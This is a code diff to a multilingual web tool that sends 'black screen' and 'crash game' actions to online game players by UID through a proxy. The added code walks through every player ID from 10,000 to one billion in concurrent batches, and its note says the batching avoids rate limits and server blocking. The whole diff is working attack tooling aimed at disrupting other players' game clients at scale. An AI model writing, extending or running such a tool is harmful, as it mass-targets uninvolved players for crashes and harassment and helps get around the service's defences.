@@ -321,6 +321,69 @@
                     <p id="comboAllStatusLog" class="hidden text-xs text-blue-300 font-medium pt-1" aria-live="polite"></p>
                 </div>
 
+                <!-- Hàng 5: Gửi theo dải ID (mặc định 10000 -> 1000000000) chạy theo từng đợt song song -->
+                <div class="bg-[#0d1117] border border-blue-500/30 rounded-xl p-4 space-y-4">
+                    <div class="flex flex-wrap items-center justify-between gap-2">
+                        <label id="lbl-range-scan" class="block text-sm font-semibold text-blue-300">
+                            إرسال حسب نطاق ID (10000 → 1000000000) على دفعات متزامنة
+                        </label>
+                        <span id="rangeProgressBadge" class="text-xs font-mono px-2 py-0.5 rounded bg-blue-500/15 text-blue-300">0 / 0</span>
+                    </div>
+
+                    <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3">
+                        <div>
+                            <label id="lbl-range-start" for="rangeStartId" class="block text-[11px] text-gray-400 mb-1">ID البداية</label>
+                            <input id="rangeStartId" type="number" min="1" max="9999999999" value="10000"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                        <div>
+                            <label id="lbl-range-end" for="rangeEndId" class="block text-[11px] text-gray-400 mb-1">ID النهاية</label>
+                            <input id="rangeEndId" type="number" min="1" max="9999999999" value="1000000000"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                        <div>
+                            <label id="lbl-range-concurrency" for="rangeConcurrency" class="block text-[11px] text-gray-400 mb-1">عدد الطلبات المتزامنة</label>
+                            <input id="rangeConcurrency" type="number" min="1" max="50" value="10"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                        <div>
+                            <label id="lbl-range-delay" for="rangeBatchDelay" class="block text-[11px] text-gray-400 mb-1">فاصل بين الدفعات (مللي ثانية)</label>
+                            <input id="rangeBatchDelay" type="number" min="0" max="60000" step="50" value="100"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                    </div>
+
+                    <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                        <div>
+                            <label id="lbl-range-action" for="rangeActionSelect" class="block text-[11px] text-gray-400 mb-1">نوع الإجراء</label>
+                            <select id="rangeActionSelect"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                                <option id="opt-range-combo" value="combo">الشاشة السوداء + كراش اللعبة</option>
+                                <option id="opt-range-black" value="black">الشاشة السوداء</option>
+                                <option id="opt-range-preset" value="preset">عمل كراش للعبة</option>
+                            </select>
+                        </div>
+                        <div>
+                            <label id="lbl-range-log-step" for="rangeLogStep" class="block text-[11px] text-gray-400 mb-1">تسجيل السجل كل (X من ID)</label>
+                            <input id="rangeLogStep" type="number" min="1" max="100000" value="100"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                    </div>
+
+                    <div class="grid grid-cols-1 sm:grid-cols-2 gap-2">
+                        <button id="rangeStartBtn" type="button" onclick="startIdRangeScan()"
+                            class="bg-blue-600 hover:bg-blue-500 active:scale-[.99] text-white font-semibold px-4 py-2.5 rounded-lg text-sm transition shadow-lg shadow-blue-600/20 flex items-center justify-center gap-2">
+                            <i class="fa-solid fa-play"></i><span id="txt-range-start-btn">بدء إرسال النطاق</span>
+                        </button>
+                        <button id="rangeStopBtn" type="button" onclick="stopIdRangeScan()" disabled
+                            class="bg-rose-600/80 hover:bg-rose-600 disabled:opacity-40 disabled:cursor-not-allowed text-white font-semibold px-4 py-2.5 rounded-lg text-sm transition flex items-center justify-center gap-1.5">
+                            <i class="fa-solid fa-stop"></i><span id="txt-range-stop-btn">إيقاف</span>
+                        </button>
+                    </div>
+                    <p id="txt-range-note" class="text-xs text-gray-500">ملاحظة: يرسل على دفعات متزامنة لتجنب تعطل المتصفح أو حظر الخادم عند النطاقات الضخمة.</p>
+                    <p id="rangeStatusLog" class="hidden text-xs text-blue-300 font-medium pt-1" aria-live="polite"></p>
+                </div>
+
                 <!-- Lịch sử gửi lệnh + Nút Clear -->
                 <div class="bg-[#0d1117] border border-[#30363d] rounded-xl p-4 space-y-3">
                     <div class="flex items-center justify-between gap-2 border-b border-[#30363d] pb-2">
@@ -692,6 +755,24 @@
                     stopComboBtn: "إيقاف الكل",
                     comboSuccess: "تم تنفيذ الشاشة السوداء + كراش اللعبة لجميع UID ({uids}) في نفس الوقت",
                     comboRunningMsg: "قيد التشغيل ({remain}ث متبقية) — جميع {total} UID في نفس الوقت",
+                    rangeLabel: "إرسال حسب نطاق ID (10000 → 1000000000) على دفعات متزامنة",
+                    rangeStartLabel: "ID البداية",
+                    rangeEndLabel: "ID النهاية",
+                    rangeConcurrencyLabel: "عدد الطلبات المتزامنة",
+                    rangeDelayLabel: "فاصل بين الدفعات (مللي ثانية)",
+                    rangeActionLabel: "نوع الإجراء",
+                    rangeActionCombo: "الشاشة السوداء + كراش اللعبة",
+                    rangeActionBlack: "الشاشة السوداء",
+                    rangeActionPreset: "عمل كراش للعبة",
+                    rangeLogStepLabel: "تسجيل السجل كل (X من ID)",
+                    rangeStartBtn: "بدء إرسال النطاق",
+                    rangeStopBtn: "إيقاف",
+                    rangeNote: "ملاحظة: يرسل على دفعات متزامنة لتجنب تعطل المتصفح أو حظر الخادم عند النطاقات الضخمة.",
+                    rangeRunningMsg: "جارٍ الإرسال ({done}/{total}) — الدفعة الحالية: {start} → {end}",
+                    rangeStoppedMsg: "تم إيقاف النطاق عند {done}/{total}",
+                    rangeFinishedMsg: "اكتمل نطاق ID ({done}/{total})",
+                    rangeBatchLog: "الدفعة {start} → {end} ({count} ID)",
+                    needValidRange: "يرجى إدخال نطاق ID صحيح بحيث يكون ID البداية ≤ ID النهاية.",
                     durationLabel: "مدة التشغيل (ثانية)",
                     intervalLabel: "فاصل التكرار لكل دورة (ثانية)",
                     startBlackBtn: "بدء الشاشة السوداء",
@@ -794,6 +875,24 @@
                     stopComboBtn: "Stop All",
                     comboSuccess: "Executed Black Screen + Crash Game for all UIDs ({uids}) simultaneously",
                     comboRunningMsg: "Running ({remain}s left) — All {total} UIDs simultaneously",
+                    rangeLabel: "Send ID Range (10000 → 1000000000) in concurrent batches",
+                    rangeStartLabel: "Start ID",
+                    rangeEndLabel: "End ID",
+                    rangeConcurrencyLabel: "Concurrent requests",
+                    rangeDelayLabel: "Batch delay (ms)",
+                    rangeActionLabel: "Action type",
+                    rangeActionCombo: "Black Screen + Crash Game",
+                    rangeActionBlack: "Black Screen",
+                    rangeActionPreset: "Crash Game",
+                    rangeLogStepLabel: "Log every (X IDs)",
+                    rangeStartBtn: "Start Range Scan",
+                    rangeStopBtn: "Stop",
+                    rangeNote: "Note: Runs in concurrent batches so huge ranges won't freeze the browser or trigger rate limits.",
+                    rangeRunningMsg: "Sending ({done}/{total}) — Batch: {start} → {end}",
+                    rangeStoppedMsg: "Range stopped at {done}/{total}",
+                    rangeFinishedMsg: "ID range completed ({done}/{total})",
+                    rangeBatchLog: "Batch {start} → {end} ({count} IDs)",
+                    needValidRange: "Please enter a valid ID range where Start ID ≤ End ID.",
                     durationLabel: "Run duration (seconds)",
                     intervalLabel: "Cycle interval (seconds)",
                     startBlackBtn: "Run Timed Black Screen",
@@ -896,6 +995,24 @@
                     stopComboBtn: "Dừng tất cả",
                     comboSuccess: "Đã chạy màn hình đen + làm sập game đồng thời cho tất cả UID ({uids})",
                     comboRunningMsg: "Đang chạy (còn {remain}s) — Tất cả {total} UID cùng lúc",
+                    rangeLabel: "Gửi theo dải ID (10000 → 1000000000) chạy từng đợt song song",
+                    rangeStartLabel: "ID bắt đầu",
+                    rangeEndLabel: "ID kết thúc",
+                    rangeConcurrencyLabel: "Số luồng chạy cùng lúc",
+                    rangeDelayLabel: "Nghỉ giữa các đợt (ms)",
+                    rangeActionLabel: "Hành động gửi",
+                    rangeActionCombo: "Màn hình đen + Làm sập game",
+                    rangeActionBlack: "Màn hình đen",
+                    rangeActionPreset: "Làm sập game",
+                    rangeLogStepLabel: "Ghi lịch sử mỗi (X ID)",
+                    rangeStartBtn: "Bắt đầu gửi dải ID",
+                    rangeStopBtn: "Dừng",
+                    rangeNote: "Lưu ý: Chạy theo từng đợt song song để tránh treo trình duyệt hoặc bị chặn request khi quét dải lớn.",
+                    rangeRunningMsg: "Đang gửi ({done}/{total}) — Đợt hiện tại: {start} → {end}",
+                    rangeStoppedMsg: "Đã dừng tại {done}/{total}",
+                    rangeFinishedMsg: "Đã hoàn tất dải ID ({done}/{total})",
+                    rangeBatchLog: "Đợt {start} → {end} ({count} ID)",
+                    needValidRange: "Vui lòng nhập dải ID hợp lệ (ID bắt đầu ≤ ID kết thúc).",
                     durationLabel: "Thời gian chạy (giây)",
                     intervalLabel: "Chu kỳ lặp mỗi lượt (giây)",
                     startBlackBtn: "Chạy màn hình đen",
@@ -998,6 +1115,24 @@
                     stopComboBtn: "全部停止",
                     comboSuccess: "已同时对所有 UID（{uids}）执行黑屏 + 游戏崩溃",
                     comboRunningMsg: "运行中（剩余 {remain}秒）— 全部 {total} 个 UID 同时执行",
+                    rangeLabel: "按 ID 范围发送（10000 → 1000000000）分批并发",
+                    rangeStartLabel: "起始 ID",
+                    rangeEndLabel: "结束 ID",
+                    rangeConcurrencyLabel: "并发请求数",
+                    rangeDelayLabel: "批次间隔（毫秒）",
+                    rangeActionLabel: "操作类型",
+                    rangeActionCombo: "黑屏 + 让游戏崩溃",
+                    rangeActionBlack: "黑屏",
+                    rangeActionPreset: "让游戏崩溃",
+                    rangeLogStepLabel: "每（X 个 ID）记录一次日志",
+                    rangeStartBtn: "开始范围发送",
+                    rangeStopBtn: "停止",
+                    rangeNote: "提示：采用分批并发发送，避免大范围扫描导致浏览器卡死或触发限流。",
+                    rangeRunningMsg: "正在发送（{done}/{total}）— 当前批次：{start} → {end}",
+                    rangeStoppedMsg: "已在 {done}/{total} 处停止",
+                    rangeFinishedMsg: "ID 范围发送完成（{done}/{total}）",
+                    rangeBatchLog: "批次 {start} → {end}（{count} 个 ID）",
+                    needValidRange: "请输入有效的 ID 范围（起始 ID ≤ 结束 ID）。",
                     durationLabel: "运行时长（秒）",
                     intervalLabel: "每轮间隔（秒）",
                     startBlackBtn: "开始定时黑屏",
@@ -1100,6 +1235,24 @@
                     stopComboBtn: "Parar Todos",
                     comboSuccess: "Tela Preta + Crash executados simultaneamente para todos os UIDs ({uids})",
                     comboRunningMsg: "Executando ({remain}s restantes) — Todos os {total} UIDs ao mesmo tempo",
+                    rangeLabel: "Enviar Intervalo de IDs (10000 → 1000000000) em lotes simultâneos",
+                    rangeStartLabel: "ID Inicial",
+                    rangeEndLabel: "ID Final",
+                    rangeConcurrencyLabel: "Requisições simultâneas",
+                    rangeDelayLabel: "Intervalo entre lotes (ms)",
+                    rangeActionLabel: "Tipo de ação",
+                    rangeActionCombo: "Tela Preta + Crashar Jogo",
+                    rangeActionBlack: "Tela Preta",
+                    rangeActionPreset: "Fazer o jogo crashar",
+                    rangeLogStepLabel: "Registrar a cada (X IDs)",
+                    rangeStartBtn: "Iniciar Intervalo",
+                    rangeStopBtn: "Parar",
+                    rangeNote: "Nota: Executa em lotes simultâneos para evitar travar o navegador ou sofrer bloqueio em faixas grandes.",
+                    rangeRunningMsg: "Enviando ({done}/{total}) — Lote: {start} → {end}",
+                    rangeStoppedMsg: "Intervalo parado em {done}/{total}",
+                    rangeFinishedMsg: "Intervalo de IDs concluído ({done}/{total})",
+                    rangeBatchLog: "Lote {start} → {end} ({count} IDs)",
+                    needValidRange: "Digite um intervalo válido onde ID Inicial ≤ ID Final.",
                     durationLabel: "Duração (segundos)",
                     intervalLabel: "Intervalo do ciclo (segundos)",
                     startBlackBtn: "Iniciar Tela Preta",
@@ -1152,6 +1305,13 @@
             notify: { running: false, stopRequested: false, runId: 0, count: 0, countdownId: null, sleepTimerId: null, config: null },
             preset: { running: false, stopRequested: false, runId: 0, count: 0, countdownId: null, sleepTimerId: null, config: null },
             combo: { running: false, stopRequested: false, runId: 0, count: 0, countdownId: null, sleepTimerId: null, config: null }
+        };
+
+        const rangeScanner = {
+            running: false,
+            stopRequested: false,
+            runId: 0,
+            sleepTimerId: null
         };
 
         function toggleSectionPanel(panelId, arrowId) {
@@ -1222,6 +1382,9 @@
             if (item.mode === "combo") {
                 return `${item.timed ? ut.comboLoopBtn : ut.comboOnceBtn}${suffix}`;
             }
+            if (item.mode === "range") {
+                return `${ut.rangeStartBtn}${suffix}`;
+            }
             return `${item.timed ? ut.loopNotifyLabel : ut.notifyLabel}${suffix}`;
         }
 
@@ -1243,11 +1406,7 @@
             listEl.innerHTML = commandHistory.map((item) => {
                 const badgeColor = item.mode === "black"
                     ? "bg-gray-700/80 text-gray-200"
-                    : item.mode === "combo"
-                        ? "bg-blue-600/30 text-blue-200"
-                        : item.mode === "preset"
-                            ? "bg-blue-600/25 text-blue-300"
-                            : "bg-blue-600/25 text-blue-300";
+                    : "bg-blue-600/30 text-blue-200";
                 const statusColor = item.ok ? "text-emerald-400" : "text-amber-300";
                 const labelText = getLocalizedHistoryLabel(item);
                 const textPreview = item.mode === "preset"
@@ -1365,12 +1524,18 @@
             btn.innerHTML = `<i class="fa-solid fa-bolt"></i><span id="txt-preset-once-btn">${ut.presetOnceBtn}</span>`;
         }
 
-        async function executeComboForAllUids(uids) {
+        async function executeBatchActionForUids(uids, mode = "combo") {
             const crashPayload = getPresetText();
             const tasks = [];
             uids.forEach((uid) => {
-                tasks.push(dispatchProxyAction({ action: "black", uid }));
-                tasks.push(dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
+                if (mode === "black") {
+                    tasks.push(dispatchProxyAction({ action: "black", uid }));
+                } else if (mode === "preset") {
+                    tasks.push(dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
+                } else {
+                    tasks.push(dispatchProxyAction({ action: "black", uid }));
+                    tasks.push(dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
+                }
             });
             const results = await Promise.all(tasks);
             const allOk = results.every((r) => r.ok);
@@ -1379,6 +1544,10 @@
                 ? `OK (${results.length}/${results.length})`
                 : `PARTIAL (${okCount}/${results.length})`;
             return { ok: allOk, status: statusText };
+        }
+
+        async function executeComboForAllUids(uids) {
+            return executeBatchActionForUids(uids, "combo");
         }
 
         async function sendComboAllOnce() {
@@ -1403,6 +1572,155 @@
 
             btn.disabled = false;
             btn.innerHTML = `<i class="fa-solid fa-layer-group"></i><span id="txt-combo-once-btn">${ut.comboOnceBtn}</span>`;
+        }
+
+        function sleepRangeMs(runId, ms) {
+            return new Promise((resolve) => {
+                if (rangeScanner.stopRequested || rangeScanner.runId !== runId || ms <= 0) {
+                    resolve();
+                    return;
+                }
+                rangeScanner.sleepTimerId = setTimeout(() => {
+                    rangeScanner.sleepTimerId = null;
+                    resolve();
+                }, ms);
+            });
+        }
+
+        function resetRangeScanUI(statusMessage = null) {
+            if (rangeScanner.sleepTimerId) {
+                clearTimeout(rangeScanner.sleepTimerId);
+                rangeScanner.sleepTimerId = null;
+            }
+            rangeScanner.running = false;
+            rangeScanner.stopRequested = false;
+
+            const ut = i18n[currentLang].uidTools;
+            const startBtn = document.getElementById("rangeStartBtn");
+            const stopBtn = document.getElementById("rangeStopBtn");
+            const statusEl = document.getElementById("rangeStatusLog");
+
+            if (startBtn) {
+                startBtn.disabled = false;
+                startBtn.innerHTML = `<i class="fa-solid fa-play"></i><span id="txt-range-start-btn">${ut.rangeStartBtn}</span>`;
+            }
+            if (stopBtn) stopBtn.disabled = true;
+            if (statusEl && statusMessage !== null) {
+                statusEl.classList.remove("hidden");
+                statusEl.textContent = statusMessage;
+            }
+        }
+
+        function stopIdRangeScan() {
+            rangeScanner.runId++;
+            rangeScanner.stopRequested = true;
+            rangeScanner.running = false;
+            if (rangeScanner.sleepTimerId) {
+                clearTimeout(rangeScanner.sleepTimerId);
+                rangeScanner.sleepTimerId = null;
+            }
+            const ut = i18n[currentLang].uidTools;
+            const badge = document.getElementById("rangeProgressBadge");
+            const currentBadgeText = badge ? badge.textContent : "0 / 0";
+            const [doneStr, totalStr] = currentBadgeText.split("/").map((s) => s.trim());
+            resetRangeScanUI(
+                ut.rangeStoppedMsg
+                    .replace("{done}", doneStr || "0")
+                    .replace("{total}", totalStr || "0")
+            );
+        }
+
+        async function startIdRangeScan() {
+            const ut = i18n[currentLang].uidTools;
+            if (rangeScanner.running) return;
+
+            const startId = Math.floor(Number(document.getElementById("rangeStartId").value));
+            const endId = Math.floor(Number(document.getElementById("rangeEndId").value));
+            const concurrency = Math.max(1, Math.min(50, Math.floor(Number(document.getElementById("rangeConcurrency").value) || 10)));
+            const delayMs = Math.max(0, Number(document.getElementById("rangeBatchDelay").value) || 0);
+            const logStep = Math.max(1, Math.floor(Number(document.getElementById("rangeLogStep").value) || 100));
+            const mode = document.getElementById("rangeActionSelect").value || "combo";
+
+            if (!Number.isFinite(startId) || !Number.isFinite(endId) || startId <= 0 || endId <= 0 || startId > endId) {
+                alert(ut.needValidRange);
+                return;
+            }
+
+            const totalIds = endId - startId + 1;
+            const runId = ++rangeScanner.runId;
+            rangeScanner.running = true;
+            rangeScanner.stopRequested = false;
+
+            const startBtn = document.getElementById("rangeStartBtn");
+            const stopBtn = document.getElementById("rangeStopBtn");
+            const badgeEl = document.getElementById("rangeProgressBadge");
+            const statusEl = document.getElementById("rangeStatusLog");
+
+            startBtn.disabled = true;
+            stopBtn.disabled = false;
+            statusEl.classList.remove("hidden");
+
+            let processed = 0;
+            let sinceLastLog = 0;
+            let batchIndex = 0;
+
+            for (let current = startId; current <= endId; current += concurrency) {
+                if (rangeScanner.stopRequested || rangeScanner.runId !== runId) {
+                    break;
+                }
+
+                const batchEnd = Math.min(endId, current + concurrency - 1);
+                const batchUids = [];
+                for (let id = current; id <= batchEnd; id++) {
+                    batchUids.push(String(id));
+                }
+
+                if (badgeEl) badgeEl.textContent = `${processed} / ${totalIds}`;
+                statusEl.textContent = ut.rangeRunningMsg
+                    .replace("{done}", String(processed))
+                    .replace("{total}", String(totalIds))
+                    .replace("{start}", String(current))
+                    .replace("{end}", String(batchEnd));
+
+                const res = await executeBatchActionForUids(batchUids, mode);
+                if (rangeScanner.stopRequested || rangeScanner.runId !== runId) {
+                    break;
+                }
+
+                processed += batchUids.length;
+                sinceLastLog += batchUids.length;
+                batchIndex++;
+
+                if (badgeEl) badgeEl.textContent = `${processed} / ${totalIds}`;
+
+                if (sinceLastLog >= logStep || batchEnd === endId) {
+                    appendCommandHistory({
+                        mode: "range",
+                        timed: true,
+                        index: batchIndex,
+                        uid: `${current} → ${batchEnd} (${ut.rangeBatchLog.replace("{start}", String(current)).replace("{end}", String(batchEnd)).replace("{count}", String(batchUids.length))})`,
+                        ok: res.ok,
+                        status: `${res.status} [${processed}/${totalIds}]`
+                    });
+                    sinceLastLog = 0;
+                }
+
+                if (rangeScanner.stopRequested || rangeScanner.runId !== runId || batchEnd >= endId) {
+                    break;
+                }
+
+                if (delayMs > 0) {
+                    await sleepRangeMs(runId, delayMs);
+                }
+            }
+
+            if (rangeScanner.runId === runId && !rangeScanner.stopRequested) {
+                resetRangeScanUI(
+                    ut.rangeFinishedMsg
+                        .replace("{done}", String(processed))
+                        .replace("{total}", String(totalIds))
+                );
+            }
         }
 
         function sleepInterruptible(runner, runId, ms) {
@@ -1836,6 +2154,22 @@
             setText("txt-combo-once-btn", ut.comboOnceBtn);
             setText("txt-combo-loop-btn", ut.comboLoopBtn);
             setText("txt-stop-combo-btn", ut.stopComboBtn);
+
+            setText("lbl-range-scan", ut.rangeLabel);
+            setText("lbl-range-start", ut.rangeStartLabel);
+            setText("lbl-range-end", ut.rangeEndLabel);
+            setText("lbl-range-concurrency", ut.rangeConcurrencyLabel);
+            setText("lbl-range-delay", ut.rangeDelayLabel);
+            setText("lbl-range-action", ut.rangeActionLabel);
+            setText("opt-range-combo", ut.rangeActionCombo);
+            setText("opt-range-black", ut.rangeActionBlack);
+            setText("opt-range-preset", ut.rangeActionPreset);
+            setText("lbl-range-log-step", ut.rangeLogStepLabel);
+            if (!rangeScanner.running) {
+                setText("txt-range-start-btn", ut.rangeStartBtn);
+            }
+            setText("txt-range-stop-btn", ut.rangeStopBtn);
+            setText("txt-range-note", ut.rangeNote);
 
             setText("txt-history-title", ut.historyTitle);
             setText("txt-clear-history", ut.clearBtn);
